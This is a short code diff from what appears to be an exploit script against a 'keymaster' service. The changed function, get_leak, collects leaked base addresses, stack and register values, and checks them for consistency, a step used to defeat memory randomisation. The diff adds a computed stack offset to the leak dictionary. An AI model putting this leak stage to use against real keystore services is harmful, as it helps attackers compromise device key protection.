@@ -148,7 +148,7 @@ def get_leak(tcp, expect=None):
         raise RuntimeError('op1 cross-check failed (unexpected keymaster build?)')
     if expect is not None and (cm_base != expect['cm_base'] or srv != expect['srv']):
         raise RuntimeError('keymaster boot state changed (cm_base/srv mismatch)')
-    q_leak = {'M_x29': m_x29, 'x20': q[18], 'x21': q[17], 'x22': q[16]}
+    q_leak = { 'S_after': m_x29 - 0xf0, 'M_x29': m_x29, 'x20': q[18], 'x21': q[17], 'x22': q[16] }
     return {'cm_base': cm_base, 'srv': srv, 'S_after': m_x29 - 0xf0,
             'M_x29': m_x29, 'q_leak': q_leak}
 
